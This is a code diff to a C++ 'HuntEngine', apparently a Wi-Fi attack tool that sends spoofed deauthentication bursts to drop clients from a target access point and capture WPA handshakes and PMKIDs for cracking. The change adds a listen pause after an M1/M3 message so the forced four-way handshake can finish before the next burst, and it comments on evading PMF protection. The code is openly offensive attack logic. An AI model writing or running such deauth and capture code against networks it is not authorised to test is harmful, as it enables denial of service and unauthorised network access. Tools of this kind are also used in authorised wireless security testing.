@@ -144,6 +144,11 @@ void HuntEngine::doStartCapturing(uint32_t nowMs) {
             phase_ = Phase::Capturing;
             phaseDeadlineMs_ = nowMs + config_.captureWindowMs;
             deauthDueMs_ = nowMs;   // armed: fire the first deauth burst on the first Capturing tick.
+            // Reset the post-M1 deauth pause for the new target (ADR-0141): nowMs (immediately elapsed,
+            // wrap-correct) means "not paused", never a 0-sentinel; lastInFlightMsgSeq_ = 0 is synchronised
+            // with collector_.retarget() having zeroed the counter, so no stale pause or spurious edge carries over.
+            pauseDeauthUntil_ = nowMs;
+            lastInFlightMsgSeq_ = 0;
             solicitDueMs_ = nowMs;  // armed: fire the first solicit auth on the first Capturing tick.
             solicitAssocPending_ = false;  // no assoc half-way through a burst across a retarget.
             qosNullDueMs_ = nowMs;  // armed: fire the first QoS-Null burst on the first Capturing tick.
@@ -351,6 +356,18 @@ HuntSnapshot HuntEngine::huntSnapshot() const {
 
 void HuntEngine::maybeTransmitDeauth(uint32_t nowMs) {
     if (transmitter_ == nullptr || !deauthArmed_) return;  // no raw-TX path, or deauth disarmed (#16/#5).
+    // Post-M1/M3 listen pause (ADR-0141, §4 #58; ports adversary:ADR-0245). The collector bumps a clockless
+    // inFlightMsgSeq() whenever it stores an M1 or M3 for the target (driver task, §4 #10); we read it here
+    // on the app task (the ADR-0033/§4 #18 lock-free pattern) and, on a change, arm a pause so our burst
+    // cannot kick the client in the M1->M2 gap and nullify the four-way the deauth itself induced. The !=
+    // edge test tolerates a one-tick-stale torn read (the next tick catches it). Composes with the cadence:
+    // deauthDueMs_ is untouched, so the burst spacing resumes once the window elapses.
+    const uint32_t seq = collector_.inFlightMsgSeq();
+    if (seq != lastInFlightMsgSeq_) {
+        lastInFlightMsgSeq_ = seq;
+        pauseDeauthUntil_ = nowMs + config_.postM1ListenMs;
+    }
+    if (!reached(nowMs, pauseDeauthUntil_)) return;  // inside the listen window: let the four-way complete.
     // PMF-aware suppression (ADR-0126): a PMF-Required AP's 802.11w stack drops our unprotected spoofed
     // deauth, so the burst only spends airtime and never forces the reassociation we need. Suppress it here
     // but keep targeting the AP — passive capture runs, and the PMF-exempt PMKID solicit (if armed) is the
